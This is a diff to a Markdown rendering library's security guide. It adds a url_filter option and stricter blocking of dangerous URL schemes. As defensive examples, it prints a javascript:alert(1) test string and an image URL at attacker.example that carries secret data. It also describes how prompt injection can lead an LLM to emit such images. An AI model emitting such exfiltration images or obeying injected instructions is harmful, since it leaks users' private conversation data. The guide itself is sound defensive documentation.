@@ -37,10 +37,11 @@ When `unsafe=False` (the default), the following are all replaced with
 
 - Block-level HTML (e.g., `<div>`, `<table>`, `<script>`)
 - Inline HTML (e.g., `<span>`, `<img>`, `<a>` tags written directly)
-- Dangerous URL schemes (e.g., `javascript:`, `vbscript:`, `data:` in links)
 
 Standard Markdown link and image syntax is not affected. Only literal HTML tags embedded
-in the Markdown source are stripped.
+in the Markdown source are stripped. A link or image with a dangerous URL scheme
+(`javascript:`, `vbscript:`, `file:`, or a `data:` URL that isn't a PNG, GIF, JPEG, or
+WebP image) keeps its text but gets an empty URL.
 
 ```{python}
 # Markdown links work fine (they produce safe, well-formed HTML)
@@ -48,7 +49,96 @@ print(markdown_to_html("[Click here](https://example.com)"))
 
 # But raw <a> tags are stripped
 print(markdown_to_html('<a href="javascript:alert(1)">Click</a>'))
+
+# And a dangerous URL in a Markdown link is blanked
+print(markdown_to_html("[Click](javascript:alert(1))"))
 ```
+
+## Controlling Where Links and Images Point
+
+Safe mode blocks raw HTML and dangerous URL schemes, but a Markdown link or image can still
+point anywhere on the web. For images, that matters even in text that looks harmless. A browser
+fetches an image as soon as the page shows it, so an image's URL can carry data off to the
+server it names without anyone clicking anything. That's how a prompt injection gets data out of
+an LLM chat. Instructions hidden in a web page or document that the model reads can get it to
+write an image like `![](https://attacker.example/log?d=...)`, with private details from the
+conversation in the URL. The attacker's server receives them the moment the reply is shown.
+
+The `url_filter=` argument decides where each link and image may point. It's a function that's
+called as `url_filter(url, image)` for each link and image, with its URL and whether it's an
+image. It returns the URL to use (the same one or another), or `None` to drop the link or image
+and keep only its text. A dropped image leaves its description. Here's a filter that keeps links
+but drops every image:
+
+```{python}
+reply = """\
+Here's the [report](https://posit.co/reports/q3) you asked for.
+![](https://attacker.example/log?d=the-secret-from-earlier)
+"""
+
+print(markdown_to_html(reply, url_filter=lambda url, image: None if image else url))
+```
+
+The function sees every link and image after parsing. That includes autolinks, reference-style
+links, and the bare URLs that the `autolink` extension turns into links. Each URL has its
+entities and backslash escapes decoded already, so it's the URL that the link really goes to.
+
+### Allowing Only Trusted Hosts
+
+To keep links and images that point to hosts you trust, check the host that the URL names:
+
+```{python}
+from urllib.parse import urlsplit
+
+TRUSTED_HOSTS = {"posit.co", "github.com"}
+
+
+def trusted_only(url, image):
+    """Keep links and images to trusted hosts over HTTPS, and drop the rest."""
+    parts = urlsplit(url)
+    if parts.scheme == "https" and parts.hostname in TRUSTED_HOSTS:
+        return url
+    return None
+
+
+reply = """\
+See [the docs](https://posit.co/docs) and [this page](https://posit.co.attacker.example).
+
+![A chart](https://github.com/posit-dev/multimark/raw/main/chart.png)
+"""
+
+print(markdown_to_html(reply, url_filter=trusted_only))
+```
+
+Compare the parsed host rather than the start of the URL. Both
+`https://posit.co.attacker.example` and `https://posit.co@attacker.example` start with
+`https://posit.co`, but neither goes there. This filter also drops relative URLs, which
+have no host. To keep them, return `url` when `parts.scheme` and `parts.netloc` are both
+empty.
+
+### Rewriting URLs
+
+A filter can also change URLs. Here, relative links are resolved against the page they were
+written for:
+
+```{python}
+from urllib.parse import urljoin
+
+BASE = "https://github.com/posit-dev/multimark/blob/main/"
+
+print(
+    markdown_to_html(
+        "See [the guide](user_guide/07-security.qmd).",
+        url_filter=lambda url, image: urljoin(BASE, url),
+    )
+)
+```
+
+Safe mode still applies to the URL the function returns. A `javascript:` URL that it returns is
+blanked like any other. URLs in raw HTML aren't passed to the function, so keep `unsafe=False`
+when filtering untrusted text. With `partial=True` (see
+[Streaming LLM Output](11-streaming.qmd)), a link whose URL is still arriving reaches the
+filter with an empty URL until the rest of the URL comes in.
 
 ## When to Use `unsafe=True`
 
@@ -112,11 +202,14 @@ your first line of defense. However, good security practice involves multiple la
 2. **Use `tagfilter`** if you need some HTML passthrough. It blocks the most dangerous
    tags while allowing benign formatting.
 
-3. **Apply a secondary HTML sanitizer** (like [Bleach](https://github.com/mozilla/bleach)
+3. **Filter link and image URLs** with `url_filter=` when the text comes from a model or
+   anyone else you don't trust. Images in particular can send data to the server they name.
+
+4. **Apply a secondary HTML sanitizer** (like [Bleach](https://github.com/mozilla/bleach)
    or [nh3](https://github.com/messense/nh3)) after rendering if your threat model
    requires belt-and-suspenders protection.
 
-4. **Set Content-Security-Policy headers** on your web server to prevent inline script
+5. **Set Content-Security-Policy headers** on your web server to prevent inline script
    execution regardless of what HTML reaches the browser.
 
 :::
